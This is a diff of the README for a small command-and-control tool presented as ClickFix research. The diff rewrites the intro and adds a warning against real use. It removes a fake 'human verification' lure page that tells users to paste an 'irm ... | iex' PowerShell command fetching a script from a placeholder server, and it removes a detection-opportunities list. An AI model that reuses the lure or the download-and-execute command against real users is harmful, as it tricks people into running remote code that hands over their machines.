@@ -1,10 +1,11 @@
 # Super-Simple-C2
-A minimal C2 framework for authorized security research, detection engineering,
-and ClickFix demonstration. Released as an open research project.
+A minimal C2 framework for designed to demonstrate the potential of disposale AI generated tooling and the dangrs of ClickFix attacks. Released as an open research project.
+
+DO NOT USE THIS ON A REAL ENGAGEMENT. NO OPSEC CONSIDERATIONS HAVE BEEN MADE.
 
 ## Overview
 
-SimpleC2 consists of two components:
+Super-SimpleC2 consists of two components:
 
 1. **Server** (`server/server.py`) - A zero-dependency Python HTTP server that
    serves the agent script, manages task queues, and provides an interactive
@@ -124,27 +125,6 @@ To demonstrate this in a lab:
 3. When a user executes the command, the agent loads in memory and calls back
 4. Use the operator CLI to interact with the agent
 
-### Example ClickFix HTML page
-
-A minimal example for lab use:
-
-```html
-<!DOCTYPE html>
-<html>
-<head><title>Verification Required</title></head>
-<body>
-  <h2>Human Verification Required</h2>
-  <p>To continue, please verify you are not a robot:</p>
-  <ol>
-    <li>Press <kbd>Windows + R</kbd></li>
-    <li>Type <code>powershell</code> and press Enter</li>
-    <li>Paste the following command and press Enter:</li>
-  </ol>
-  <pre><code>irm http://your-server:8443/script.ps1 | iex</code></pre>
-  <p>Verification will complete automatically.</p>
-</body>
-</html>
-```
 
 ## File Transfer
 
@@ -169,28 +149,6 @@ Place a file in `server/uploads/` on the server, then:
 
 The agent downloads the file from the server and writes it to the specified
 path on the target.
-
-## Detection Opportunities
-
-This tool is intentionally simple and leaves many artifacts that defenders can
-detect:
-
-**Network:**
-- Plain HTTP (no TLS) to a non-standard port
-- Predictable URL patterns (`/script.ps1`, `/api/tasks/`, `/api/register`)
-- Regular 5-second polling cadence
-- JSON payloads over HTTP
-
-**Endpoint (PowerShell):**
-- `irm | iex` pattern in command line
-- PowerShell process with network connections to non-standard ports
-- `CSharpCodeProvider` or `CodeDom.Compiler` in .NET assembly loads
-- In-memory assembly compilation
-- `System.Web.Script.Serialization.JavaScriptSerializer` loading
-
-**Endpoint (Process):**
-- `cmd.exe` child processes spawned from PowerShell
-- Unexpected network connections from PowerShell
 
 ## Limitations
 
